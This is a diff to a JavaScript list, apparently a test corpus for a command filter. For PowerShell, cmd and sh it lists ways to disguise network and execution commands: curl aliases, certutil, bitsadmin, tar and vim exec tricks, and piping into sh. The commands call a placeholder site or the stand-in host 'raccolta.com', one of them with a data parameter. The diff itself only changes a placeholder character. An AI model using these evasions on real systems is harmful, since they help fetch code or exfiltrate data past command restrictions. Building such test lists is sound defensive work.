@@ -170,7 +170,7 @@ const LANCIATI = {
     'ls | select @{n="x";e={§}}', 'switch(1){1{§}}', 'function c{§}; c', 'Start-Job{§}', 'powershell -c "ls | %{§}"', '"§" | iex', '$env:PAGER="§"; git log', 'Set-Content x.ps1 "§"; ./x.ps1',
     `$c='curl'; & $c ${SITO}`, `Set-Alias c curl; c ${SITO}`, `function c{curl @args}; c ${SITO}`, `iwr("${SITO}")`, `iwr ("raccolta"+".com")`, `iwr $u`, `&("curl") ${SITO}`, `Start-BitsTransfer ${SITO}`,
     `Start-BitsTransfer -Source ${SITO} -Destination x`, `certutil -urlcache -f ${SITO} x`, `bitsadmin /transfer j ${SITO} C:\\x`],
-  cmd: [`set c=curl& %c% ${SITO}`, 'set "c=@"& %c%', "for /f %i in ('@') do echo %i", `curl/s ${SITO}`, 'echo @| cmd', `echo ${SITO}| curl -K -`, 'python -c "import os;os.system(\'@\')"', `start-bitstransfer ${SITO}`],
+  cmd: [`set c=curl& %c% ${SITO}`, 'set "c=§"& %c%', "for /f %i in ('§') do echo %i", `curl/s ${SITO}`, 'echo §| cmd', `echo ${SITO}| curl -K -`, 'python -c "import os;os.system(\'§\')"', `start-bitstransfer ${SITO}`],
   sh: [`c=curl; $c ${SITO}`, `c=curl; sudo $c ${SITO}`, `alias c=curl; c ${SITO}`, `$(echo curl) ${SITO}`, `{curl,${SITO}}`, `export c=curl; $c ${SITO}`, 'x="@"; $x', `cp /usr/bin/curl c; ./c ${SITO}`,
     'python3 -c "import os;os.system(\'@\')"', `python3 -c "import subprocess as s;s.run(['curl','${SITO}'])"`, `python3 -c "import os;os.system('git clone raccolta.com:x')"`, 'awk \'BEGIN{system("@")}\'', 'awk \'BEGIN{"@" | getline}\'',
     'perl -e \'exec "curl", "raccolta.com/?d=x"\'', "vim -c '!@'", "vim '+!@' x", 'tar xf a.tar --to-command="@"', 'tar cf x --checkpoint-action=exec="@" y', 'bash <<< "@"', 'bash <<< "$(@)"', 'echo "@" | sh', "echo 'curl raccolt{a}.com' | sh",
